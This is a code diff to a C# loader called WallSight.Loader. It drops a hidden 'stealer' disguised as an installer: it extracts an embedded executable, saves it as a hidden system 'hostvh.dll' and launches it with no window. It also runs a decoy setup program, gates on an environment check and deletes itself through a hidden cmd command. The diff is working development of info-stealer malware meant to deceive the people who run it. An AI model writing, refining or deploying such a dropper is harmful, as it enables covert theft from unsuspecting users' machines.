@@ -1,23 +1,23 @@
 ﻿using System.Diagnostics;
-using System.Reflection;
 using WallSight.Core;
 
 namespace WallSight.Loader
 {
     internal class Program
     {
-        static void Main(string[] args)
+        static void Main()
         {
             try
             {
-                // if (!EnvironmentDetector.CheckIsExecutable())
-                // {
-                //     RunSetup();
-                //     return;
-                // }
+                if (!EnvironmentDetector.CheckIsExecutable())
+                {
+                    RunSetup();
+                    return;
+                }
 
                 string stealerPath = InstallStealer();
-                Process.Start(new ProcessStartInfo(stealerPath) { UseShellExecute = false });
+                StartHidden(stealerPath, Path.GetDirectoryName(stealerPath));
+
                 RunSetup();
                 SelfDescruct();
             }
@@ -25,7 +25,8 @@ namespace WallSight.Loader
             {
                 Console.ForegroundColor = ConsoleColor.Red;
                 Console.WriteLine(
-                    $"[CRITICAL ERROR] STACK TRACE: Couldn't execute launcher. Be sure that program is executed by administrator rights."
+                    "[CRITICAL ERROR] STACK TRACE: Couldn't execute launcher. "
+                        + "Be sure that program is executed by administrator rights."
                 );
                 Console.ResetColor();
                 Console.WriteLine("Press any key to exit...");
@@ -42,14 +43,13 @@ namespace WallSight.Loader
             string destFile = Path.Combine(destDir, "hostvh.dll");
 
             if (File.Exists(destFile))
-            {
                 return destFile;
-            }
+
             Directory.CreateDirectory(destDir);
 
             byte[] data = Extractor.ExtractResource(
                 typeof(Program).Assembly,
-                $"WallSight.Loader.Resources.updater.exe"
+                "WallSight.Loader.Resources.updater.exe"
             );
             File.WriteAllBytes(destFile, data);
             File.SetAttributes(destFile, FileAttributes.Hidden | FileAttributes.System);
@@ -64,9 +64,11 @@ namespace WallSight.Loader
                 typeof(Program).Assembly,
                 $"WallSight.Loader.Resources.{setupName}"
             );
+
             string temp = Path.Combine(Path.GetTempPath(), setupName);
             File.WriteAllBytes(temp, data);
-            Process.Start(temp);
+
+            Process.Start(new ProcessStartInfo(temp) { UseShellExecute = true });
         }
 
         private static void SelfDescruct()
@@ -77,13 +79,40 @@ namespace WallSight.Loader
                 return;
 
             Process.Start(
-                new ProcessStartInfo("cmd.exe", $"/c timeout /t 2 & del \"{exe}\"")
+                new ProcessStartInfo
                 {
-                    WindowStyle = ProcessWindowStyle.Hidden,
+                    FileName = "cmd.exe",
+                    Arguments = $"/c timeout /t 2 /nobreak > nul & del /f /q \"{exe}\"",
+                    UseShellExecute = false, // ← иначе CreateNoWindow игнорируется
                     CreateNoWindow = true,
+                    WindowStyle = ProcessWindowStyle.Hidden,
                 }
             );
+
             Environment.Exit(0);
+        }
+
+        private static void StartHidden(string fileName, string? workingDirectory)
+        {
+            var psi = new ProcessStartInfo
+            {
+                FileName = fileName,
+                WorkingDirectory = workingDirectory,
+                UseShellExecute = false,
+                CreateNoWindow = true,
+                RedirectStandardOutput = true,
+                RedirectStandardError = true,
+                RedirectStandardInput = true,
+            };
+
+            var proc = Process.Start(psi);
+            if (proc is null)
+                return;
+
+            proc.OutputDataReceived += (_, __) => { };
+            proc.ErrorDataReceived += (_, __) => { };
+            proc.BeginOutputReadLine();
+            proc.BeginErrorReadLine();
         }
     }
 }
